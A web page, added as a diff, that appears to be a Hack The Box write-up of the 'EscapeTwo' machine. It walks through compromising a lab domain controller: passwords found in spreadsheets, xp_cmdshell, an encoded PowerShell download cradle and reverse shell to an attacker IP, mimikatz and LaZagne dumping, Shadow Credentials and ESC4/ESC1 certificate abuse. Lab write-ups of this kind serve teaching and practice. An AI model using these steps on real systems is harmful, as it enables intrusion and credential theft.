@@ -1,0 +1,227 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>EscapeTwo - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="EscapeTwo, an easy Hack The Box machine: credentials hidden in spreadsheets, xp_cmdshell, WriteOwner over a CA account, Shadow Credentials and ESC4 into ESC1.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">EscapeTwo</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-04-09">April 9, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>25 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">MSSQL</span>
+                <span class="writeup-tag">xp_cmdshell</span>
+                <span class="writeup-tag">Shadow Credentials</span>
+                <span class="writeup-tag">ADCS</span>
+                <span class="writeup-tag">ESC4</span>
+                <span class="writeup-tag">ESC1</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/escapetwo/escapetwo.png" alt="EscapeTwo" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>Escape Two is a Windows domain controller. As usual we start with a pair of credentials: <code>rose</code> / <code>KxEPkKe6R8su</code>.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/01.png" alt="As is common in real life Windows pentests, you will start this box with credentials for t" width="1093" height="125" loading="lazy" decoding="async"></figure>
+<p>The scan shows the full AD stack plus MSSQL on 1433 and WinRM on 5985:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/02.png" alt="nmap -p53,88,135,139,389,445,464,593,636,1433,3268,3269,5985,9389,47001,49664 ,49665 496" width="1732" height="750" loading="lazy" decoding="async"></figure>
+<p>MSSQL identifies itself as SQL Server 2019, and SMB confirms a domain controller for <code>sequel.htb</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/03.png" alt="name: Microsoft SQL Server 2019 RTM" width="1282" height="908" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/04.png" alt="SMB 10.10.11.51 445 DCo1 *1 Windows 10.0 Build 17763 x64 (name:DCO1) (domain:sequel.htb)" width="1500" height="143" loading="lazy" decoding="async"></figure>
+
+<h2 id="shares">SMB shares and a spreadsheet full of passwords</h2>
+<p>With rose's credentials we list the shares. "Accounting Department" is the obvious one, and <code>Users</code> can be read too:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/05.png" alt="smbmap -H 10.10.11.51 -u rose -p KxEPkKe6R8su" width="1061" height="304" loading="lazy" decoding="async"></figure>
+<p>We walk into <code>Users</code> and its subfolders:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/06.png" alt=") smbmap -H 10.10.11.51 -u rose -p KxEPkKe6R8su -r Users" width="973" height="293" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/07.png" alt=") smbmap -H 10.10.11.51 -u rose -p KxEPkKe6R8su -r &#x27;Users\Default" width="1632" height="574" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/08.png" alt="+ IP: 10.10.11.51:445 Name: DCO1.sequel.htb" width="946" height="315" loading="lazy" decoding="async"></figure>
+<p>Inside the accounting share there are two spreadsheets. They refuse to open in LibreOffice, but an <code>.xlsx</code> is just a ZIP of XML, so we decompress it directly:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/09.png" alt="file #1: bad zipfile offset (local header sig):" width="746" height="333" loading="lazy" decoding="async"></figure>
+<p>Once extracted we can read the XML with <code>xmllint</code>. The interesting file is <code>sharedStrings.xml</code>, which holds every string used in the sheet:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/10.png" alt="“http://schemas .openxmlformats .org/officeDocument/2006/extended-properties” xmlns:vt=ht" width="1888" height="353" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/11.png" alt="sst xmlns=http://schemas.openxmlformats.org/spreadsheetml/2006/main count=25 uniqueCo" width="1057" height="403" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/12.png" alt="s1" width="528" height="298" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/13.png" alt="si" width="522" height="303" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/14.png" alt="si" width="533" height="319" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/15.png" alt="t xml:space=preserveNULL/t" width="537" height="283" loading="lazy" decoding="async"></figure>
+<p>And there they are: account and password pairs sitting in the spreadsheet.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/16.png" alt="angela@sequel.htb - 0fwz7Q4mSpurIt99" width="446" height="150" loading="lazy" decoding="async"></figure>
+<p>From <code>sheet1.xml</code> we also pull the email addresses into a clean user list:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/17.png" alt="xmllint --format sheetl.xml  cat -1 xml  grep display  awk -F &#x27;display&#x27; &#x27;print $2&#x27;" width="1893" height="262" loading="lazy" decoding="async"></figure>
+<p>The second spreadsheet is less fruitful, but its metadata is not:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/18.png" alt="file #1: bad zipfile offset (local header sig): @" width="666" height="375" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/19.png" alt="cp:coreProperties xmlns:cp=http://schemas.openxmlformats.org/package/2006/metadata/core-" width="1913" height="344" loading="lazy" decoding="async"></figure>
+<p>There is also a binary, <code>printerSettings1.bin</code>, worth remembering for later if we need another route:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/20.png" alt=".rw-r--r-- root root 2.6 KB Tue Jan 1 00:00:00 1980 BJprinterSettingsi.bin" width="951" height="216" loading="lazy" decoding="async"></figure>
+
+<h2 id="mssql">MSSQL: from login to RCE</h2>
+<p>With the <code>sa</code> credentials we connect to MSSQL. The <code>-N -C</code> flags skip the self-signed certificate check, which is what blocks the connection by default:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/21.png" alt="sqlemd -S 10.10.11.51 -U sa -P &#x27;MSSQLP@sswOrd!&#x27; -N -C" width="661" height="181" loading="lazy" decoding="async"></figure>
+<p>We are in, but so far only with the default databases:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/22.png" alt="1 SELECT name FROM master.dbo.sysdatébaées" width="618" height="245" loading="lazy" decoding="async"></figure>
+<p><code>xp_cmdshell</code> works, so we can already run commands as the SQL service account:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/23.png" alt="Changed database context to &#x27;master&#x27;." width="1910" height="210" loading="lazy" decoding="async"></figure>
+<p>If it had been disabled, this is the standard pair of statements to turn it back on:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/24.png" alt="Configuration option &#x27;show advanced options&#x27; changed from 1 to 1. Run the RECONFIGURE stat" width="1136" height="580" loading="lazy" decoding="async"></figure>
+<p>We confirm we are on DC01 itself:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/25.png" alt="1 EXEC xp_cmdshell &#x27;hostname’" width="408" height="311" loading="lazy" decoding="async"></figure>
+<p>A raw command channel is awkward, so we upgrade to a proper shell. Nishang's ConPtyShell is the usual choice on Windows:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/26.png" alt="M8 Bugbounty BN EPT B OSINT M Vulnerabilities W Privilege esc" width="941" height="512" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/27.png" alt="Invoke-ConPtyShell -RemoteIp 10.10.14.15 -RemotePort 443 -Rows 44 -Cols 184%" width="853" height="91" loading="lazy" decoding="async"></figure>
+<p>We base64-encode the download cradle because it has to travel through <code>xp_cmdshell</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/28.png" alt="SQBFAFgAKABOAGUAdwA tAEBAYgBqAGUAYwBOACAATgB1AHQALgBOAGUAdWBDAGWAaQBT1AGAAdAAPACAAZABVAHCA" width="1878" height="152" loading="lazy" decoding="async"></figure>
+<p>Then we serve the script over HTTP, listen on 443, and call it from MSSQL:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/29.png" alt="1 EXEC xp_cmdshell &#x27;powershell -e SQBFAFgAKABOAGUAdwAtAEBAYgBqAGUAYwBOACAATGB1AHQALgBOAGU" width="1895" height="104" loading="lazy" decoding="async"></figure>
+<p>The first attempt does not come back, so we fall back to a plain encoded reverse shell and from there launch ConPTY. Either way, remember to fix the TTY once you land.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/30.png" alt="Baccounting_2024 =accounts Jcredentials £¥desktop.ini BJInvoke-ConPtyShell.psli Jusers" width="1353" height="939" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/31.png" alt="Directory: C:\Users\sql_svc\Desktop" width="784" height="339" loading="lazy" decoding="async"></figure>
+<p>The shell is running as <code>sql_svc</code>, and the <code>Users</code> folder hints at the next target: <code>ryan</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/32.png" alt="12/25/2024  3:10 AM Administrator" width="674" height="240" loading="lazy" decoding="async"></figure>
+
+<h2 id="bloodhound">BloodHound and the ADCS detour</h2>
+<p>We upload SharpHound, collect the domain and open the archive in BloodHound:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/33.png" alt="PS C:\Users\sql_svc\Desktop Invoke-WebRequest http://10.10.14.15/SharpHound.ps1 -OutFile" width="1129" height="892" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/34.png" alt="PS C:\Users\sql_svc\Desktop Import-Module .\SharpHound.psi" width="743" height="115" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/35.png" alt="4/10/2025 9:14 PM 9210 NGZ1ZGIhNTUtZGMXZi00MzRhLTkxYZzUtZWNjYjMINGU4YZNL.bin" width="1127" height="276" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/36.png" alt=")" width="755" height="424" loading="lazy" decoding="async"></figure>
+<p>Kerberoasting comes up: <code>sql_svc</code> has an SPN, so we can request a ticket for it:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/37.png" alt="sequel.htb/sql_svc.DC@1 sql_svc CN=SQLRUserGroupSQLEXPRESS,CN=Users,DC=sequel,DC=htb 2024-" width="1870" height="759" loading="lazy" decoding="async"></figure>
+<p>We also check SYSVOL and the certificate service, because <code>Cert Publishers</code> in the ACLs usually means there is an AD CS to attack:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/38.png" alt=") smbmap -H 10.10.11.51 -u rose -p KxEPkKe6R8su -r &#x27;SYSVOL" width="979" height="502" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/39.png" alt="PS C:\Users\sql_svc\Desktop Get-Service -Name CertSvc" width="710" height="218" loading="lazy" decoding="async"></figure>
+<p>An ESC8-style check against the CA is possible, but the account lacks the rights it needs:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/40.png" alt="python3 scanner.py -dc-ip 10.10.11.51 sequel.htb/rose:KxEPkKe6R8su" width="949" height="349" loading="lazy" decoding="async"></figure>
+<p>Running certipy's template enumeration from the box shows the CA but no low-hanging template yet:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/41.png" alt="* Using current user&#x27;s unrolled group SIDs for vulnerability checks." width="1377" height="770" loading="lazy" decoding="async"></figure>
+
+<h2 id="ryan">Finding ryan</h2>
+<p>Before going deeper into AD CS, we revisit the credentials file we built from the spreadsheets and the local enumeration. Ports, services and a full LDAP dump with <code>oscar</code> give us more context:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/42.png" alt="PS C:\Users\sql_svc\Desktop netstat -an  Select-String &#x27;TCP.*LISTENING&#x27;" width="826" height="809" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/43.png" alt="angela@sequel.htb - 0fwz7Q4mSpurIt99" width="1545" height="409" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/44.png" alt="ldapdomaindump -u &#x27;sequel.htb\oscar&#x27; -p &#x27;86LxLBMgEWaKUnBG&#x27; 10.10.11.51" width="1577" height="264" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/45.png" alt="Oscar Martinez  Oscar Martinez" width="1912" height="123" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/46.png" alt="bloodhound-python -c all -u &#x27;oscar&#x27; -p &#x27;86LxLBMgEWaKUnBG&#x27; -ns 10.10.11.51 -d sequel.htb" width="924" height="122" loading="lazy" decoding="async"></figure>
+<p>The SQL configuration file even spells out which account the service runs under:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/47.png" alt="SQLCOLLATION=SQL_Latini_General CP1 CI_AS" width="487" height="281" loading="lazy" decoding="async"></figure>
+<p>And the domain dump hands us ryan's password. It was just a matter of enumerating more.</p>
+<p>Ryan can use WinRM, so we log in with evil-winrm:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/48.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_d" width="815" height="282" loading="lazy" decoding="async"></figure>
+<p>His group memberships are not glamorous, but BloodHound shows the interesting part: ryan has <strong>WriteOwner</strong> over <code>ca_svc</code>, the certificate authority's service account.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/49.png" alt="Memberof" width="514" height="527" loading="lazy" decoding="async"></figure>
+
+<h2 id="writeowner">Messing with ca_svc</h2>
+<p>We upload PowerView and take ownership of the account, then grant ourselves full control over it:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/50.png" alt="Info: Uploading /home/lordvortex/Academia/maquinas/maquina/content/PowerView.psl to C:\Use" width="1265" height="404" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/51.png" alt="*Evil-WinRM* PS C:\Users\ryan\Documents Set-ExecutionPolicy Bypass -Scope Process" width="911" height="197" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/52.png" alt="*Evil-WinRM* PS C:\Users\ryan\Documents Add-DomainObjectAcl -Rights &#x27;All&#x27; -TargetIdentity" width="1388" height="119" loading="lazy" decoding="async"></figure>
+<p>The natural next step is a password reset, but it is denied even after taking ownership:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/53.png" alt="Warning: Set-DomainUserPassword Error setting password for user &#x27;ca_svc&#x27; : Exception cal" width="1881" height="149" loading="lazy" decoding="async"></figure>
+<p>We retry as a proper PSCredential, in case the issue is the security context:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/54.png" alt="*Evil-WinRM* PS C:\Users\ryan\Documents $Cred = New-Object System.Management.Automation.P" width="1348" height="121" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/55.png" alt="*Evil-WinRM*" width="1427" height="153" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/56.png" alt="Warning: Set-DomainUserPassword Error setting password for user &#x27;ca_svc&#x27; : Exception cal" width="1887" height="224" loading="lazy" decoding="async"></figure>
+<p>Still denied. ca_svc is protected against this kind of reset, which fits an account tied to AD CS. We look for other loot while we have a shell: mimikatz for memory, domain trusts, cached tickets, and LaZagne for autologon secrets:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/57.png" alt="*Evil-WinRM* PS C:\Users\ryan\Documents .\mimikatz.exe privilege::debug exit" width="900" height="352" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/58.png" alt="*Evil-WinRM* PS C:\Users\ryan\Documents cmd /c netdom query /domain:sequel.htb trust" width="949" height="254" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/59.png" alt="*Evil-WinRM* PS C:\Users\ryan\Documents .\mimikatz.exe kerberos::list exit" width="862" height="323" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/60.png" alt="Some AutoLogon credentials were found" width="548" height="139" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/61.png" alt="*Evil-WinRM* PS C:\Users\ryan\Documents .\LaZagne.exe all" width="725" height="392" loading="lazy" decoding="async"></figure>
+
+<h2 id="linux">Taking over ca_svc from Linux</h2>
+<p>The Windows path is blocked, so we repeat the takeover with Impacket, which gives finer control. First we change the object owner:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/62.png" alt=") owneredit.py -action write -target ca_svc -new-owner ryan sequel.htb/ryan:WqSZAF6CysDQbG" width="986" height="243" loading="lazy" decoding="async"></figure>
+<p>Then we rewrite the DACL to give ryan FullControl over ca_svc:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/63.png" alt="» dacledit.py -action &#x27;write&#x27; -rights &#x27;FullControl&#x27; -principal ryan -target ca_svc sequel." width="1175" height="171" loading="lazy" decoding="async"></figure>
+<p>Now the password change goes through, and we can authenticate as ca_svc:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/64.png" alt="SMB 10.10.11.51 445 DCo1 * Windows 10.0 Build 17763 x64 (name:DCO1) (domain:sequel.htb)" width="1488" height="165" loading="lazy" decoding="async"></figure>
+<p>The catch is that ca_svc immediately resets its password, so a plain login is short-lived. But with full control over the object we can do something better: a <strong>Shadow Credential</strong>, which only needs write access to <code>msDS-KeyCredentialLink</code>.</p>
+<p>pywhisker adds the key credential and exports the certificate and private key:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/65.png" alt="python3 pywhisker.py -d sequel.htb -u ryan -p WQSZAF6CysDQbGb3 --target ca_svc -" width="1566" height="299" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/66.png" alt="python3 pywhisker.py -d sequel.htb -u ryan -p WQSZAF6CysDQbGb3 --target ca_svc -" width="1386" height="343" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/67.png" alt="@ =/home/1/A/m/maquina/content/pywhisker/pywhisker  on ®p main ?23  ¢  «" width="1010" height="115" loading="lazy" decoding="async"></figure>
+<p>With the certificate we ask for a TGT via PKINIT:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/68.png" alt="python3 gettgtpkinit.py -cert-pem test2 cert.pem -key-pem test2 priv.pem sequel.htb/ca_s" width="1187" height="345" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/69.png" alt="INFO:minikerberos:08be@8af48361033faeef2bfd076a361a6d5fc2ecd16933eed65f77419b9378b" width="999" height="45" loading="lazy" decoding="async"></figure>
+<p>And using the session key we recover ca_svc's NTLM hash. The first attempt just needs <code>KRB5CCNAME</code> pointing at the ccache:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/70.png" alt="python3 getnthash.py -key 08be08af48361033faeef2bfd076a361a6d5fc2ecd16933eed65f77419b937" width="1567" height="385" loading="lazy" decoding="async"></figure>
+<p>Hash in hand, we confirm it works:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/71.png" alt="SMB 10.10.11.51 445 DCo1 * Windows 10.0 Build 17763 x64 (name:DCO1) (domain:sequel.htb)" width="1491" height="140" loading="lazy" decoding="async"></figure>
+
+<h2 id="esc4">ESC4 into ESC1</h2>
+<p>Now that we control ca_svc, certipy can enumerate properly. It finds 34 templates:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/72.png" alt="certipy find -u ca_svc@sequel.htb -hashes :3b181b914e7a9d5508eale20bc2b7fce ~dc-ip 10.10" width="1664" height="398" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/73.png" alt="Certificate Authorities" width="1002" height="933" loading="lazy" decoding="async"></figure>
+<p>The <code>DunderMifflinAuthentication</code> template has dangerous write permissions: <code>Cert Publishers</code> can modify it, and ca_svc is a member of that group.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/74.png" alt="Write Property Principals : SEQUEL.HTB\Domain Admins" width="1108" height="177" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/75.png" alt="Certification Certification" width="553" height="102" loading="lazy" decoding="async"></figure>
+<p>That is ESC4: write access over a template lets us rewrite its configuration, in this case turning it into an ESC1 template that lets us request a certificate for any user.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/76.png" alt="ESC4 is when a user has write privileges over a certificate template. This can for instanc" width="989" height="266" loading="lazy" decoding="async"></figure>
+<p>We overwrite the template:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/77.png" alt=") certipy template -username ca_svc@sequel.htb -hashes :3b181b914e7a9d5508eale28bc2b7fce ~" width="1342" height="188" loading="lazy" decoding="async"></figure>
+<p>And immediately request a certificate with <code>administrator@sequel.htb</code> as the UPN. On this box you have to be quick: the template is reverted, so ESC4 and ESC1 have to happen back to back.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/78.png" alt=") certipy req -username ca_svc@sequel.htb -hashes :3b181b914e7a9d5508eale20bc2b7fce -ca se" width="1891" height="397" loading="lazy" decoding="async"></figure>
+<p>Certipy authenticates with the PFX and returns the Administrator hash:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/79.png" alt="; Eerttpy auth -pfx admini&#x27;strator.pf;( -dc-ip 10.10.11.51" width="1187" height="280" loading="lazy" decoding="async"></figure>
+<p>We validate it and log in as Administrator:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/80.png" alt="SMB 10.10.11.51 445 DCo1 * Windows 10.0 Build 17763 x64 (name:DCO1) (domain:sequel.htb)" width="1489" height="120" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/escapetwo/81.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1392" height="298" loading="lazy" decoding="async"></figure>
+
+        </div>
+  </article>
+</body>
+</html>
